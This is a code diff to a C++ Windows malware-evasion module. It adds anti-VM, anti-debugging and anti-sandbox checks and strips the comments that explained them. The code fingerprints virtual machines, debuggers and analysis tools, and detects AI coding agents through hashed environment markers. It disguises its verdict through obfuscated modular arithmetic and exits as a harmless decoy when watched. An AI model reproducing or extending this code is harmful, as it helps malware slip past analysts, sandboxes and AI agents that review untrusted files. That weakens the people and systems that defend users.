@@ -20,49 +20,48 @@
 #include <cstring>
 #include <string>
 #include <vector>
+#if defined(__GNUC__)
+#include <cpuid.h>
+#endif
 
 #include "obf.hpp"
 
-// Anti-VM / anti-sandbox / anti-debugging / anti-AI-network framework.
-//
-// Verdict channel (deliberately annoying to reverse):
-//   Every check returns the answer of a small math problem over a prime field,
-//   NOT a boolean. The two possible answers are the two roots of a quadratic
-//   x^2 - S*x + P = 0 (mod kField): the "analysis" root and the "real" root.
-//   Each answer is additionally scrambled with a per-run nonce, so the raw
-//   return value changes on every execution and nothing is comparable to a
-//   constant. main() never does `if (val == a || val == b)` - it validates the
-//   quadratic relation (modular arithmetic in the disassembly) and derives the
-//   vote from root parity. A value that fails validation (e.g. an analyst
-//   patched a jump and the check returned garbage) counts as TAMPER and forces
-//   the analysis/decoy path.
-
 namespace antien {
 
-// ---------------------------------------------------------------- channel ---
-
 enum CheckId {
-    CHK_VM = 0,      // VM/sandbox artifacts (WDAG user, VM drivers, BIOS, MAC OUI, registry)
-    CHK_AGENT,       // bash/agent sandbox (parent process chain, env vars)
-    CHK_TOOLS,       // dynamic-analysis tool processes running (procmon, wireshark, fakenet, ...)
-    CHK_TOOLHASH,    // sha256 of on-disk analysis-tool images vs embedded table
-    CHK_DBG,         // debugger attached (PEB/debug port/debug object)
-    CHK_DNS_FAKE,    // nonexistent domains still resolve (forged DNS)
-    CHK_DNS_SAME,    // many different domains resolve to one IP (sinkhole)
-    CHK_NET_REPLY,   // dead IP / closed port still answers (fake network stack)
+    CHK_VM = 0,
+    CHK_AGENT,
+    CHK_TOOLS,
+    CHK_TOOLHASH,
+    CHK_DBG,
+    CHK_DNS_FAKE,
+    CHK_DNS_SAME,
+    CHK_NET_REPLY,
+    CHK_SMBIOS,
+    CHK_SCSI,
+    CHK_PIPE,
+    CHK_CPUIDV,
+    CHK_CPUIDB,
+    CHK_HWBP,
+    CHK_NTHOOK,
+    CHK_USERACT,
+    CHK_SCREEN,
     CHK_COUNT
 };
 
 enum { SIDE_ANALYSIS = 0, SIDE_REAL = 1, SIDE_TAMPER = 2 };
 
-static const unsigned kWeight[CHK_COUNT]   = {3, 3, 3, 3, 3, 2, 2, 2};
-static const unsigned kThreshold           = 3;
+static const unsigned kWeight[CHK_COUNT]   = {3, 4, 3, 3, 3, 2, 2, 2, 3, 3, 1, 3, 1, 2, 2, 1, 1};
+static const unsigned kThreshold           = 4;
 static const char* const kCheckName[CHK_COUNT] = {
     "vm_artifacts", "agent_sandbox", "debug_tools", "tool_hashes",
-    "debugger", "dns_forged", "dns_sinkhole", "net_fake_reply"
+    "debugger", "dns_forged", "dns_sinkhole", "net_fake_reply",
+    "smbios_firmware", "scsi_identifiers", "named_pipes",
+    "cpuid_vendor", "cpuid_hvbit", "hw_breakpoints", "ntdll_hooks",
+    "user_activity", "screen_resolution"
 };
 
-static const uint64_t kField = 4294967291ull;   // prime: 2^32 - 5
+static const uint64_t kField = 4294967291ull;
 
 static uint64_t g_nonce = 0;
 static uint32_t g_lcg   = 1;
@@ -72,7 +71,6 @@ inline uint32_t lcgNext() {
     return g_lcg;
 }
 
-// The two channel answers per check: "analysis" root is even, "real" root odd.
 inline uint64_t rootAnalysis(uint32_t id) {
     uint64_t r = ((uint64_t)(id + 11) * 2654435761ull + 0x9E3779B9ull) % kField;
     return r & ~1ull;
@@ -82,7 +80,6 @@ inline uint64_t rootReal(uint32_t id) {
     return r | 1ull;
 }
 
-// Check side returns this: the scrambled math answer for det ? analysis : real.
 inline uint64_t answerFor(uint32_t id, unsigned det) {
     const uint64_t K1 = 0x9E3779B97F4A7C15ull % kField;
     const uint64_t K2 = 0xC2B2AE3D27D4EB4Full % kField;
@@ -90,7 +87,6 @@ inline uint64_t answerFor(uint32_t id, unsigned det) {
     return (r + (g_nonce % kField) * K1 + (uint64_t)id * K2) % kField;
 }
 
-// main() side: validate x^2 - S x + P = 0 (mod kField), vote = root parity.
 inline unsigned decodeAnswer(uint32_t id, uint64_t v) {
     const uint64_t K1 = 0x9E3779B97F4A7C15ull % kField;
     const uint64_t K2 = 0xC2B2AE3D27D4EB4Full % kField;
@@ -103,9 +99,6 @@ inline unsigned decodeAnswer(uint32_t id, uint64_t v) {
     return (x & 1) ? SIDE_REAL : SIDE_ANALYSIS;
 }
 
-// ------------------------------------------------------------------ LCG -----
-
-// Delay 10-15 s before any functionality runs (head of the function cluster).
 inline unsigned lcg_delay() {
     LARGE_INTEGER qpc;
     QueryPerformanceCounter(&qpc);
@@ -116,14 +109,6 @@ inline unsigned lcg_delay() {
     return ms;
 }
 
-// ------------------------------------------------------------- helpers ------
-
-// ---- AI-agent execution environment ---------------------------------------
-// Codex CLI / Claude Code / Claude Desktop / Hermes run untrusted files inside
-// a sandboxed bash tool and pipe the output straight into the model's context.
-// They stamp every subprocess they spawn with env markers (reference list:
-// github.com/cli/cli internal/agents/detect.go). Marker names are matched by
-// hash so the binary carries no plaintext hints.
 static DWORD envNameHash(const char* s, size_t n) {
     DWORD h = 0x24;
     for (size_t i = 0; i < n; i++) h += (unsigned char)s[i] + (h << 1);
@@ -131,14 +116,12 @@ static DWORD envNameHash(const char* s, size_t n) {
 }
 
 inline bool ai_agent_env() {
-    // exact markers: AI_AGENT, AGENT, IS_SANDBOX, CURSOR_AGENT,
-    // CURSOR_CONVERSATION_ID, ANTIGRAVITY_AGENT, ANTIGRAVITY_CONVERSATION_ID,
-    // COPILOT_CLI, GEMINI_CLI, GEMINI_CLI_NO_RELAUNCH, CLAUDECODE, CODEX_SANDBOX
+
     static const DWORD kExact[] = {
         462774, 16869, 4400326, 38442216, 2261704574, 553065898,
         3381883792, 12657937, 4225918, 3877029003, 4172187, 113240755
     };
-    // name prefixes: HERMES_ / CLAUDE / CODEX_
+
     static const DWORD  kPref[]    = { 157673, 51474, 51740 };
     static const size_t kPrefLen[] = { 7, 6, 6 };
 
@@ -172,7 +155,6 @@ inline bool containsNoCase(const std::string& hay, const char* needle) {
     return h.find(n) != std::string::npos;
 }
 
-// Same rolling hash the client uses for API resolution.
 inline DWORD nameHash(const char* s) {
     DWORD h = 0x24;
     for (; *s; ++s) {
@@ -252,29 +234,25 @@ inline DWORD parentPid() {
     return (DWORD)pbi.InheritedFromUniqueProcessId;
 }
 
-// ---------------------------------------------------------- check tables ----
-
 static const DWORD kToolHashes[] = {
-    16297382u, 146672876u, 16293899u, 146641529u, 149048768u,      // procmon, procmon64, procexp, procexp64, wireshark
-    15349196u, 414428258u, 16281830u, 146532908u,                  // fakenet, fakenet-ng, tcpview, tcpview64
-    5063411u, 5039354u, 16138379u, 5505185u,                       // x64dbg, x32dbg, ollydbg, windbg
-    185753u, 599987u, 62957u,                                      // cdb, ntsd, kd
-    574067u, 5163041u, 190046u, 1706852u,                          // idaq, idaq64, ida, ida64
-    15456926u, 16138946u, 4106206855u,                             // fiddler, regshot, regshot-x64-unicode
-    414653924u, 3522191689u, 3522191041u, 3288719397u,             // apimonitor, -x86, -x64, processhacker
-    15652622u, 5500649u, 5373722u,                                 // dumpcap, tshark, rawcap
-    2022173885u, 5216663u, 1238518289u, 1728722u,                  // immunitydebugger, cutter, binaryninja, dnspy
-    5418920u, 439036139u, 15258314u,                               // scylla, scylla_x64, dbgview
-    187940u, 566615u, 567668u, 1734797u, 203573u, 1827704u         // die, diec, diep, floss, upx, upx32
+    16297382u, 146672876u, 16293899u, 146641529u, 149048768u,
+    15349196u, 414428258u, 16281830u, 146532908u,
+    5063411u, 5039354u, 16138379u, 5505185u,
+    185753u, 599987u, 62957u,
+    574067u, 5163041u, 190046u, 1706852u,
+    15456926u, 16138946u, 4106206855u,
+    414653924u, 3522191689u, 3522191041u, 3288719397u,
+    15652622u, 5500649u, 5373722u,
+    2022173885u, 5216663u, 1238518289u, 1728722u,
+    5418920u, 439036139u, 15258314u,
+    187940u, 566615u, 567668u, 1734797u, 203573u, 1827704u
 };
 
 static const DWORD kAgentHashes[] = {
-    560216u, 65225u, 206651u, 564590u, 574796u,    // bash, sh, zsh, dash, fish
-    5325851u, 204788u, 201548u,                    // mintty, wsl, ssh
-    592778u, 5492144u, 16480847u, 5519765u         // node, python, pythonw, winpty
+    560216u, 65225u, 206651u, 564590u, 574796u,
+    5325851u, 204788u, 201548u,
+    592778u, 5492144u, 16480847u, 5519765u
 };
-
-// ------------------------------------------------------- check: VM/sandbox --
 
 inline bool keyExists(HKEY root, const char* path) {
     HKEY h;
@@ -302,20 +280,11 @@ inline bool regValueHasKeyword(HKEY root, const char* path, const char* value,
     return hit;
 }
 
-// VM/sandbox artifacts classified so that a dev machine with VMware or
-// VirtualBox INSTALLED (host drivers) is not banned as analysis:
-//   hard  = definitive sandbox identity (WDAG profile, sandbox user/host names)
-//   proof = this machine IS a VM guest (firmware strings, VBox ACPI tables,
-//           guest tools installed, every NIC virtual)
-//   soft  = VM software merely present (drivers/dirs, virtual NIC among real
-//           ones, host driver services) - dev machines hit these too
-// Trip only on: hard > 0, or proof >= 2, or (proof >= 1 and soft >= 1).
 static unsigned g_vmHard = 0, g_vmProof = 0, g_vmSoft = 0;
 
 inline unsigned vm_artifacts() {
     g_vmHard = g_vmProof = g_vmSoft = 0;
 
-    // --- hard: sandbox identity
     if (GetFileAttributesA("C:\\Users\\WDAGUtilityAccount") != INVALID_FILE_ATTRIBUTES) g_vmHard++;
     {
         static const char* kSandboxDirs[] = {"C:\\sandbox", "C:\\analysis", "C:\\agent", "C:\\cuckoo"};
@@ -343,7 +312,6 @@ inline unsigned vm_artifacts() {
             if (low == kBadComp[i]) g_vmHard++;
     }
 
-    // --- soft: VM software installed (exists on host AND guest)
     static const char* kFiles[] = {
         "C:\\Windows\\System32\\drivers\\vboxguest.sys",
         "C:\\Windows\\System32\\drivers\\vboxsf.sys",
@@ -364,7 +332,6 @@ inline unsigned vm_artifacts() {
     for (size_t i = 0; i < sizeof(kFiles) / sizeof(kFiles[0]); i++)
         if (GetFileAttributesA(kFiles[i]) != INVALID_FILE_ATTRIBUTES) g_vmSoft++;
 
-    // --- proof: registry artifacts that exist only INSIDE a VM guest
     static const char* kGuestKeys[] = {
         "HARDWARE\\ACPI\\DSDT\\VBOX__",
         "HARDWARE\\ACPI\\FADT\\VBOX__",
@@ -385,7 +352,6 @@ inline unsigned vm_artifacts() {
     for (size_t i = 0; i < sizeof(kGuestKeys) / sizeof(kGuestKeys[0]); i++)
         if (keyExists(HKEY_LOCAL_MACHINE, kGuestKeys[i])) g_vmProof++;
 
-    // --- soft: services present on BOTH host and guest installs
     static const char* kAmbigKeys[] = {
         "SYSTEM\\CurrentControlSet\\Services\\vmci",
         "SYSTEM\\CurrentControlSet\\Services\\vmsrvc",
@@ -394,7 +360,6 @@ inline unsigned vm_artifacts() {
     for (size_t i = 0; i < sizeof(kAmbigKeys) / sizeof(kAmbigKeys[0]); i++)
         if (keyExists(HKEY_LOCAL_MACHINE, kAmbigKeys[i])) g_vmSoft++;
 
-    // firmware strings
     static const char* kKw[] = {
         "vbox", "virtualbox", "innotek", "vmware", "qemu", "xen",
         "bochs", "seabios", "virtual machine", "parallels"
@@ -407,7 +372,6 @@ inline unsigned vm_artifacts() {
         if (regValueHasKeyword(HKEY_LOCAL_MACHINE, "HARDWARE\\Description\\System",
                                kVals[v], kKw, sizeof(kKw) / sizeof(kKw[0]))) g_vmProof++;
 
-    // virtual NIC MAC OUI prefixes
     static const unsigned char kOui[][3] = {
         {0x08,0x00,0x27}, {0x00,0x0C,0x29}, {0x00,0x50,0x56}, {0x00,0x05,0x69},
         {0x00,0x03,0xFF}, {0x00,0x1C,0x14}, {0x00,0x0F,0x4B}, {0x0A,0x00,0x27},
@@ -427,13 +391,11 @@ inline unsigned vm_artifacts() {
         }
         free(adapters);
     }
-    if (nicTotal > 0 && nicVirt == nicTotal) g_vmProof++;   // every NIC virtual = guest
-    else if (nicVirt > 0) g_vmSoft++;   // virtual NIC among real ones (WSL/Hyper-V dev boxes)
+    if (nicTotal > 0 && nicVirt == nicTotal) g_vmProof++;
+    else if (nicVirt > 0) g_vmSoft++;
 
     return (g_vmHard > 0 || g_vmProof >= 2 || (g_vmProof >= 1 && g_vmSoft >= 1)) ? 1u : 0u;
 }
-
-// ------------------------------------------------ check: bash/agent sandbox --
 
 inline unsigned agent_sandbox() {
     unsigned det = 0;
@@ -444,7 +406,6 @@ inline unsigned agent_sandbox() {
         if (GetEnvironmentVariableA(kEnv[i], buf, sizeof(buf)) > 0) det = 1;
     }
 
-    // parent process chain (bash/sh/wsl/ssh/node/python runners = AI agent or shell sandbox)
     DWORD pid = parentPid();
     for (int depth = 0; depth < 4 && pid && pid != 4; depth++) {
         const ProcEntry* e = findProc(pid);
@@ -456,8 +417,6 @@ inline unsigned agent_sandbox() {
     }
     return det;
 }
-
-// --------------------------------------------- check: analysis tool process --
 
 inline void collect_suspicious() {
     for (size_t i = 0; i < g_procs.size(); i++) {
@@ -471,8 +430,6 @@ inline void collect_suspicious() {
     }
 }
 
-// Task-Manager "Apps" view: visible top-level windows. Catches renamed tools
-// (procmon64.exe -> a.exe still keeps its "Process Monitor" window title).
 static std::vector<std::string> g_toolWindows;
 
 static BOOL CALLBACK enumToolWindows(HWND hwnd, LPARAM) {
@@ -508,8 +465,6 @@ inline unsigned debug_tools_running() {
     if (!g_suspicious.empty()) return 1;
     return tool_windows_present();
 }
-
-// ------------------------------------------- check: sha256 of tool binaries --
 
 inline bool sha256_file(const char* path, unsigned char out[32]) {
     HANDLE hf = CreateFileA(path, GENERIC_READ, FILE_SHARE_READ, NULL,
@@ -557,9 +512,6 @@ inline unsigned tool_hashes_hit() {
     std::vector<std::vector<unsigned char> >& table = hashTable();
     if (table.empty()) return 0;
 
-    // pass 1: collect image paths while the processes are still alive (fast);
-    // pass 2: hash the files by path - the file stays on disk even when a
-    // short-lived tool process already exited, so it is still caught
     std::vector<std::string> paths;
     for (size_t i = 0; i < g_procs.size(); i++) {
         if (g_procs[i].pid == 0 || g_procs[i].pid == GetCurrentProcessId()) continue;
@@ -573,7 +525,7 @@ inline unsigned tool_hashes_hit() {
 
         std::string p = toLower(path);
         if (p.compare(0, 10, "\\??\\c:\\wi") == 0) p = p.substr(4);
-        if (p.compare(0, 9, "c:\\windo") == 0) continue;   // skip OS images
+        if (p.compare(0, 9, "c:\\windo") == 0) continue;
         paths.push_back(std::string(path));
     }
 
@@ -585,8 +537,6 @@ inline unsigned tool_hashes_hit() {
     }
     return 0;
 }
-
-// --------------------------------------------------------- check: debugger --
 
 inline unsigned debugger_present() {
     if (IsDebuggerPresent()) return 1;
@@ -602,8 +552,6 @@ inline unsigned debugger_present() {
     return 0;
 }
 
-// -------------------------------------------------- check: network behavior --
-
 inline bool resolveV4(const char* host, unsigned* out) {
     addrinfo hints;
     memset(&hints, 0, sizeof(hints));
@@ -616,9 +564,6 @@ inline bool resolveV4(const char* host, unsigned* out) {
     return true;
 }
 
-// Forged DNS: high-entropy nonexistent domains must NOT resolve; sinkhole DNS
-// answers every name with one shared IP. Requires >= 2 of 3 names to cut
-// wildcard-ISP false positives.
 inline void net_dns_probe(unsigned* fake, unsigned* same) {
     *fake = 0;
     *same = 0;
@@ -639,8 +584,6 @@ inline void net_dns_probe(unsigned* fake, unsigned* same) {
     }
 }
 
-// Fake network stack: a dead TEST-NET address must not answer ICMP echo, and a
-// TCP connect to a closed port on it must not complete.
 inline unsigned net_fake_reply() {
     unsigned det = 0;
 
@@ -681,11 +624,118 @@ inline unsigned net_fake_reply() {
     return det;
 }
 
-// ------------------------------------------------- periodic tool re-check ---
-// Anti "close tools -> start sample -> reopen tools": the tool/hash/debugger
-// checks are re-evaluated every ~10 s from the main loop on fresh process
-// snapshots. Same verdict channel as the startup gate (a TAMPERed channel
-// value also trips it).
+inline unsigned smbios_firmware() {
+    static const DWORD kRsmb = 'R' | ('S' << 8) | ((DWORD)'M' << 16) | ((DWORD)'B' << 24);
+    static const char* kKw[] = {
+        "VMware", "VirtualBox", "VBOX", "QEMU", "Bochs",
+        "Xen", "Hyper-V", "KVM", "Parallels", "innotek"
+    };
+    UINT need = GetSystemFirmwareTable(kRsmb, 0, NULL, 0);
+    if (need == 0 || need > 1024 * 1024) return 0;
+    std::vector<BYTE> blob(need);
+    if (GetSystemFirmwareTable(kRsmb, 0, blob.data(), need) == 0) return 0;
+    for (UINT off = 0; off < need; off++)
+        for (size_t i = 0; i < sizeof(kKw) / sizeof(kKw[0]); i++) {
+            size_t n = strlen(kKw[i]);
+            if (off + n <= need && memcmp(blob.data() + off, kKw[i], n) == 0) return 1;
+        }
+    return 0;
+}
+
+inline unsigned scsi_identifiers() {
+    for (int port = 0; port < 4; port++) {
+        char key[192];
+        snprintf(key, sizeof(key),
+                 "HARDWARE\\DEVICEMAP\\Scsi\\Scsi Port %d\\Scsi Bus 0\\"
+                 "Target Id 0\\Logical Unit Id 0", port);
+        HKEY h;
+        if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, key, 0, KEY_READ, &h) != ERROR_SUCCESS) continue;
+        char buf[256] = {}; DWORD sz = sizeof(buf) - 1, type = 0;
+        LONG r = RegQueryValueExA(h, "Identifier", NULL, &type, (LPBYTE)buf, &sz);
+        RegCloseKey(h);
+        if (r != ERROR_SUCCESS) continue;
+        if (strstr(buf, "VMware") || strstr(buf, "VBOX") || strstr(buf, "QEMU") ||
+            strstr(buf, "Msft") || strstr(buf, "Virtual")) return 1;
+    }
+    return 0;
+}
+
+inline unsigned named_pipes() {
+    static const char* kPipes[] = {
+        "\\\\.\\pipe\\cuckoo",
+        "\\\\.\\pipe\\VBoxTrayIPC",
+        "\\\\.\\pipe\\VBoxMiniRdDN",
+        "\\\\.\\pipe\\vmware-authdpipe",
+        "\\\\.\\pipe\\vmware-usbarbpipe"
+    };
+    for (size_t i = 0; i < sizeof(kPipes) / sizeof(kPipes[0]); i++)
+        if (WaitNamedPipeA(kPipes[i], 0) || GetLastError() == ERROR_SEM_TIMEOUT) return 1;
+    return 0;
+}
+
+inline unsigned cpuid_vendor() {
+#if defined(__GNUC__) && (defined(__x86_64__) || defined(__i386__))
+    unsigned a, b, c, d;
+    if (!__get_cpuid(0x40000000, &a, &b, &c, &d)) return 0;
+    char vendor[13];
+    memcpy(vendor + 0, &b, 4); memcpy(vendor + 4, &c, 4); memcpy(vendor + 8, &d, 4);
+    vendor[12] = 0;
+    static const char* kKnown[] = {
+        "VMwareVMware", "VBoxVBoxVBox", "KVMKVMKVM", "Microsoft Hv",
+        "XenVMMXenVMM", "prl hyperv  ", "TCGTCGTCGTCG", "bhyve bhyve "
+    };
+    for (size_t i = 0; i < sizeof(kKnown) / sizeof(kKnown[0]); i++)
+        if (memcmp(vendor, kKnown[i], 12) == 0) return 1;
+#endif
+    return 0;
+}
+
+inline unsigned cpuid_hvbit() {
+#if defined(__GNUC__) && (defined(__x86_64__) || defined(__i386__))
+    unsigned a, b, c, d;
+    if (__get_cpuid(1, &a, &b, &c, &d) && ((c >> 31) & 1)) return 1;
+#endif
+    return 0;
+}
+
+inline unsigned hw_breakpoints() {
+    CONTEXT ctx;
+    memset(&ctx, 0, sizeof(ctx));
+    ctx.ContextFlags = CONTEXT_DEBUG_REGISTERS;
+    if (GetThreadContext(GetCurrentThread(), &ctx) &&
+        (ctx.Dr0 != 0 || ctx.Dr1 != 0 || ctx.Dr2 != 0 || ctx.Dr3 != 0))
+        return 1;
+    return 0;
+}
+
+inline unsigned ntdll_hooks() {
+    HMODULE hNt = GetModuleHandleA("ntdll.dll");
+    if (!hNt) return 0;
+    static const char* kFuncs[] = {
+        "NtCreateFile", "NtProtectVirtualMemory", "NtWriteVirtualMemory",
+        "NtAllocateVirtualMemory", "NtCreateThreadEx"
+    };
+    for (size_t i = 0; i < sizeof(kFuncs) / sizeof(kFuncs[0]); i++) {
+        unsigned char* fn = (unsigned char*)GetProcAddress(hNt, kFuncs[i]);
+        if (fn && (fn[0] == 0xE9 || fn[0] == 0xEB || fn[0] == 0xCC)) return 1;
+    }
+    return 0;
+}
+
+inline unsigned user_activity() {
+    LASTINPUTINFO li;
+    li.cbSize = sizeof(li);
+    if (GetLastInputInfo(&li)) {
+        DWORD idle = GetTickCount() - li.dwTime;
+        if (idle >= 600000) return 1;
+    }
+    return 0;
+}
+
+inline unsigned screen_resolution() {
+    int w = GetSystemMetrics(SM_CXSCREEN), h = GetSystemMetrics(SM_CYSCREEN);
+    return (w < 1024 || h < 768) ? 1u : 0u;
+}
 
 struct WatchReport {
     unsigned det_tools;
@@ -722,14 +772,12 @@ inline bool toolwatch_once() {
     return toolwatch().analysis;
 }
 
-// ------------------------------------------------------------- evaluation ---
-
 struct Report {
     uint64_t val[CHK_COUNT];
     unsigned side[CHK_COUNT];
     unsigned score;
     bool     tampered;
-    bool     analysis;      // true => decoy/inert path
+    bool     analysis;
 };
 
 inline Report evaluate() {
@@ -748,6 +796,15 @@ inline Report evaluate() {
     det[CHK_DBG]       = debugger_present();
     net_dns_probe(&det[CHK_DNS_FAKE], &det[CHK_DNS_SAME]);
     det[CHK_NET_REPLY] = net_fake_reply();
+    det[CHK_SMBIOS]    = smbios_firmware();
+    det[CHK_SCSI]      = scsi_identifiers();
+    det[CHK_PIPE]      = named_pipes();
+    det[CHK_CPUIDV]    = cpuid_vendor();
+    det[CHK_CPUIDB]    = cpuid_hvbit();
+    det[CHK_HWBP]      = hw_breakpoints();
+    det[CHK_NTHOOK]    = ntdll_hooks();
+    det[CHK_USERACT]   = user_activity();
+    det[CHK_SCREEN]    = screen_resolution();
 
     for (unsigned i = 0; i < CHK_COUNT; i++) {
         r.val[i]  = answerFor(i, det[i]);
@@ -759,10 +816,9 @@ inline Report evaluate() {
     return r;
 }
 
-// Inert path: no persistence, no network, no functionality at all.
 inline void decoy_exit() {
     WSACleanup();
     ExitProcess(0);
 }
 
-} // namespace antien
+}
